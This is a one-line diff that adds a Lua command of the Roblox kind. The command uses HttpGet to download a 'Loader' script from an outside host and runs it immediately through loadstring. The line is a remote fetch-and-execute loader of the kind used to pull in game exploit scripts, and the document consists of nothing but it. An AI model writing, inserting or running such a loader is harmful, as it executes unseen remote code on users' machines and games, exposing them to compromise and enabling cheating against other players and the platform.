@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://redyn.my/Red/Loader/44cb27fba8.lua"))()
